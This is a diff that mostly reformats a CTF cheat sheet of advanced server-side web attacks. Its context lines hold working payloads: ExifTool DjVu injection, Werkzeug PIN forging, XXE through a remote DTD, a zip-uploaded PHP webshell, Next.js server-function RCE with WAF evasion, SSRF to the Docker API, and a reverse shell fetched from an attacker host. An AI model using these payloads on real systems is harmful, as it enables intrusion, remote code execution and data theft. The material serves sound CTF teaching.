@@ -1,6 +1,7 @@
 # CTF Web - Advanced Server-Side Techniques
 
 ## Table of Contents
+
 - [ExifTool CVE-2021-22204 — DjVu Perl Injection (0xFun 2026)](#exiftool-cve-2021-22204--djvu-perl-injection-0xfun-2026)
 - [Go Rune/Byte Length Mismatch + Command Injection (VuwCTF 2025)](#go-runebyte-length-mismatch--command-injection-vuwctf-2025)
 - [Zip Symlink Path Traversal (UTCTF 2024)](#zip-symlink-path-traversal-utctf-2024)
@@ -41,6 +42,7 @@
 **Vulnerability:** DjVu ANTa annotation chunk parsed with Perl `eval`.
 
 **Craft minimal DjVu exploit:**
+
 ```python
 import struct
 
@@ -109,12 +111,15 @@ zip -y exploit.zip file.txt
 ## Path Traversal Bypass Techniques
 
 ### Brace Stripping
+
 `{.}{.}/flag.txt` → `../flag.txt` after processing
 
 ### Double URL Encoding
+
 `%252E%252E%252F` → `../` after two decode passes
 
 ### Python os.path.join
+
 `os.path.join('/app/public', '/etc/passwd')` → `/etc/passwd` (absolute path ignores prefix)
 
 ---
@@ -124,7 +129,9 @@ zip -y exploit.zip file.txt
 **Pattern (Meowy, Nullcon 2026):** Flask app with Werkzeug debugger enabled + weak session secret.
 
 **Attack chain:**
+
 1. **Session secret brute-force:** When secret is generated from weak RNG (e.g., `random_word` library, short strings):
+
    ```bash
    flask-unsign --unsign --cookie "eyJ..." --wordlist wordlist.txt
    # Or brute-force programmatically:
@@ -134,17 +141,22 @@ zip -y exploit.zip file.txt
            print(f"Secret: {word}, Data: {data}")
        except: pass
    ```
+
 2. **Forge admin session:** Once secret is known, forge `is_admin=True`:
+
    ```bash
    flask-unsign --sign --cookie '{"is_admin": true}' --secret "found_secret"
    ```
+
 3. **SSRF via pycurl:** If `/fetch` endpoint uses pycurl, target `http://127.0.0.1/admin/flag`
 4. **Header bypass:** Some endpoints check `X-Fetcher` or similar custom headers — include in SSRF request
 
 **Werkzeug debugger RCE:** If `/console` is accessible:
+
 1. **Read system identifiers via SSRF:** `/etc/machine-id`, `/sys/class/net/eth0/address`
 2. **Get console SECRET:** Fetch `/console` page, extract `SECRET = "..."` from HTML
 3. **Compute PIN cookie:**
+
    ```python
    import hashlib
    h = hashlib.sha1()
@@ -157,7 +169,9 @@ zip -y exploit.zip file.txt
    pin = "-".join([num[:3], num[3:6], num[6:]])
    pin_hash = hashlib.sha1(f"{pin} added salt".encode()).hexdigest()[:12]
    ```
+
 4. **Execute via gopher SSRF:** If direct access is blocked, use gopher to send HTTP request with PIN cookie:
+
    ```python
    cookie = f"{cookie_name}={int(time.time())}|{pin_hash}"
    req = f"GET /console?__debugger__=yes&cmd={cmd}&frm=0&s={secret} HTTP/1.1\r\nHost: 127.0.0.1:5000\r\nCookie: {cookie}\r\n\r\n"
@@ -174,6 +188,7 @@ zip -y exploit.zip file.txt
 **Pattern (PDFile, PascalCTF 2026):** Upload endpoint filters keywords ("file", "flag", "etc") in uploaded XML, but external DTD fetched via HTTP is NOT filtered.
 
 **Technique:** Host malicious DTD on webhook.site or attacker server:
+
 ```xml
 <!-- Remote DTD (hosted on webhook.site) -->
 <!ENTITY % data SYSTEM "file:///app/flag.txt">
@@ -190,6 +205,7 @@ zip -y exploit.zip file.txt
 **Key insight:** XML parser fetches and processes external DTD without applying the upload keyword filter. Response includes flag in parsed field.
 
 **Setup with webhook.site API:**
+
 ```python
 import requests
 TOKEN = requests.post("https://webhook.site/token").json()["uuid"]
@@ -203,11 +219,13 @@ requests.put(f"https://webhook.site/token/{TOKEN}/request/...",
 ## Path Traversal: URL-Encoded Slash Bypass
 
 **`%2f` bypass:** Nginx route matching doesn't decode `%2f` but filesystem does:
+
 ```bash
 curl 'https://target/public%2f../nginx.conf'
 # Nginx sees "/public%2f../nginx.conf" → matches /public/ route
 # Filesystem resolves to /public/../nginx.conf → /nginx.conf
 ```
+
 **Also try:** `%2e` for dots, double encoding `%252f`, backslash `\` on Windows.
 
 ---
@@ -217,9 +235,11 @@ curl 'https://target/public%2f../nginx.conf'
 **Pattern (Web 2 Doc 1/2):** App converts user-supplied URL to PDF using WeasyPrint. Attachment fetches bypass internal header checks and can read local files.
 
 ### Variant 1: Blind SSRF via Attachment Oracle
+
 WeasyPrint `<a rel="attachment" href="...">` fetches the URL in a separate codepath without `X-Fetcher` or similar internal headers. If the target is localhost-only, the attachment fetch succeeds from localhost.
 
 **Boolean oracle:** Embedded file appears in PDF only when target returns HTTP 200:
+
 ```python
 # Check for embedded attachment in PDF
 def has_attachment(pdf_bytes):
@@ -235,10 +255,12 @@ for i in range(flag_len):
 ```
 
 ### Variant 2: Local File Read via file:// Attachment
+
 ```html
 <!-- Host this HTML, submit URL to converter -->
 <link rel="attachment" href="file:///flag.txt">
 ```
+
 **Extract:** `pdfdetach -save 1 -o flag.txt output.pdf`
 
 **Key insight:** WeasyPrint processes `<link rel="attachment">` and `<a rel="attachment">` -- both can reference `file://` or internal URLs. The attachment is embedded in the PDF as a file stream.
@@ -250,12 +272,15 @@ for i in range(flag_len):
 **Pattern (CVE DB):** Search input interpolated into `/.../i` regex in MongoDB query. Break out of regex to inject arbitrary JS conditions.
 
 **Injection payload:**
+
 ```text
 a^/)||(<JS_CONDITION>)&&(/a^
 ```
+
 This breaks the regex context and injects a boolean condition. Result count reveals truth value.
 
 **Binary search extraction:**
+
 ```python
 def oracle(condition):
     # Inject into regex context
@@ -290,11 +315,13 @@ for i in range(length):
 **Pattern (WordPress Static Site Generator):** Go app renders templates with Pongo2. Template parameter has path traversal allowing rendering of uploaded files.
 
 **Attack chain:**
+
 1. Upload file containing: `{% include "/flag.txt" %}`
 2. Get upload ID from session cookie (base64 decode, extract hex ID)
 3. Request render with traversal: `/generate?template=../uploads/<id>/pwn`
 
 **Pongo2 SSTI payloads:**
+
 ```text
 {% include "/etc/passwd" %}
 {% include "/flag.txt" %}
@@ -310,6 +337,7 @@ for i in range(length):
 **Pattern (virus_analyzer):** App accepts ZIP uploads, extracts to web-accessible directory, serves extracted files.
 
 **Exploit:**
+
 ```bash
 # Create PHP webshell
 echo '<?php echo file_get_contents("/flag.txt"); ?>' > shell.php
@@ -319,6 +347,7 @@ curl -F 'zipfile=@payload.zip' http://target/
 ```
 
 **Variants:**
+
 - If `system()` blocked ("Cannot fork"), use `file_get_contents()` or `readfile()`
 - If `.php` blocked, try `.phtml`, `.php5`, `.phar`, or upload `.htaccess` first
 - Race condition: file may be deleted after extraction -- access immediately
@@ -330,6 +359,7 @@ curl -F 'zipfile=@payload.zip' http://target/
 **Pattern (Flowt Theory 2):** App uses `basename()` to prevent path traversal in file viewer, but it only strips directory components. Hidden/dot files in the same directory are still accessible.
 
 **Exploit:**
+
 ```bash
 # basename() allows .lock, .htaccess, etc.
 curl "http://target/?view_receipt=.lock"
@@ -348,6 +378,7 @@ curl "http://target/?view_receipt=secret_XXXXXXXX"
 ### Step 1 — Identify RSC via HTTP headers
 
 Intercept form submissions in the Network tab. RSC-specific headers:
+
 ```http
 POST / HTTP/1.1
 Next-Action: 7fc5b26191e27c53f8a74e83e3ab54f48edd0dbd
@@ -357,6 +388,7 @@ Content-Type: multipart/form-data; boundary=----x
 ```
 
 Confirm the server function name in client JS bundles:
+
 ```javascript
 createServerReference("7fc5b26191e27c53f8a74e83e3ab54f48edd0dbd", callServer, void 0, findSourceMapURL, "greetUser")
 ```
@@ -366,6 +398,7 @@ createServerReference("7fc5b26191e27c53f8a74e83e3ab54f48edd0dbd", callServer, vo
 Craft a fake Flight chunk in the multipart form body. The `_prefix` field contains the payload. The constructor chain (`constructor → constructor → Function`) enables arbitrary JavaScript execution on the server.
 
 Request structure:
+
 ```http
 POST / HTTP/1.1
 Host: target
@@ -395,12 +428,14 @@ throw Object.assign(new Error('NEXT_REDIRECT'), {
 ```
 
 The server responds with:
+
 ```http
 HTTP/1.1 303 See Other
 x-action-redirect: /login?a=<exfiltrated_data>;push
 ```
 
 Example — confirm RCE with `process.pid`:
+
 ```javascript
 throw Object.assign(new Error('NEXT_REDIRECT'), {
   digest: `NEXT_REDIRECT;push;/login?a=${process.pid};307;`
@@ -413,17 +448,20 @@ throw Object.assign(new Error('NEXT_REDIRECT'), {
 When keywords like `child_process`, `execSync`, `mainModule` are blocked (403 response with "WAF Alert"):
 
 1. **String concatenation:**
+
    ```javascript
    p['main'+'Module']['requ'+'ire']('chi'+'ld_pro'+'cess')
    ```
 
 2. **Hex encoding:**
+
    ```javascript
    '\x63\x68\x69\x6c\x64\x5f\x70\x72\x6f\x63\x65\x73\x73'  // child_process
    '\x65\x78\x65\x63\x53\x79\x6e\x63'                        // execSync
    ```
 
 3. **Combined in payload:**
+
    ```javascript
    var p=process;
    var m=p['main'+'Module'];
@@ -456,6 +494,7 @@ Object.keys(process.mainModule.require('http'))
 ### Step 6 — Lateral movement to internal services
 
 After discovering internal services (e.g., from hint files):
+
 ```javascript
 // Use nc to reach internal HTTP services
 var p=process;var m=p['main'+'Module'];var r=m['requ'+'ire'];
@@ -480,6 +519,7 @@ throw Object.assign(new Error('NEXT_REDIRECT'),
 **Pattern (Moby Dock):** Web app with SSRF vulnerability exposes unauthenticated Docker daemon API on port 2375. Chain SSRF through an internal proxy endpoint to relay POST requests and achieve RCE.
 
 **Step 1 — Discover internal services via SSRF:**
+
 ```bash
 # Enumerate localhost ports through SSRF
 curl "http://target/validate?url=http://localhost:2375/version"
@@ -487,6 +527,7 @@ curl "http://target/validate?url=http://localhost:8090/docs"
 ```
 
 **Step 2 — Extract files from running containers via Docker archive endpoint:**
+
 ```bash
 # List containers
 curl "http://target/validate?url=http://localhost:2375/containers/json"
@@ -513,6 +554,7 @@ curl "http://target/validate?url=http://localhost:8090/request?method=post\
 ```
 
 **For reverse shell access:**
+
 ```bash
 # 1. Download shell script into container
 # Cmd: ["wget", "http://attacker/shell.sh", "-O", "/tmp/shell.sh"]
@@ -522,8 +564,9 @@ curl "http://target/validate?url=http://localhost:8090/request?method=post\
 ```
 
 **Key Docker API endpoints for exploitation:**
+
 | Endpoint | Method | Purpose |
-|----------|--------|---------|
+| ---------- | -------- | --------- |
 | `/version` | GET | Confirm Docker API access |
 | `/containers/json` | GET | List running containers |
 | `/containers/<id>/archive?path=<path>` | GET | Extract files (tar format) |
@@ -545,6 +588,7 @@ curl "http://target/validate?url=http://localhost:8090/request?method=post\
 **Requires:** Java 11 (not 17+) — ysoserial gadgets fail on Java 17+ due to module access restrictions.
 
 **XML payload example with Spring beans for RMI callback:**
+
 ```xml
 <data xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
       xmlns:java="http://java.sun.com">
@@ -577,12 +621,15 @@ java -cp ysoserial.jar ysoserial.exploit.JRMPListener 1099 CommonsBeanutils1 'ba
 **Requires:** `AllowOverride FileInfo` in userdir config.
 
 **Attack chain:**
+
 1. Upload `.htaccess` to subdirectory via SFTP (Secure File Transfer Protocol):
+
 ```apache
 ErrorDocument 404 "%{file:/etc/passwd}"
 ```
-2. Request a nonexistent URL in that directory to trigger the 404 handler
-3. Read PHP source via `cat -v` to see raw content:
+1. Request a nonexistent URL in that directory to trigger the 404 handler
+2. Read PHP source via `cat -v` to see raw content:
+
 ```apache
 ErrorDocument 404 "%{file:/var/www/html/stats.php}"
 ```
@@ -598,6 +645,7 @@ ErrorDocument 404 "%{file:/var/www/html/stats.php}"
 **Pattern:** PHP code blocks a specific input value via string equality check, then interpolates the input into a filesystem path. Path normalization bypasses the string check while resolving to the blocked resource.
 
 **Vulnerable code:**
+
 ```php
 if ($_POST['name'] == "GM") die("you can not view&save with 'GM'");
 $db = sqlite_open("/var/game_db/gamesim_" . $_SESSION['scrap'] . ".db");
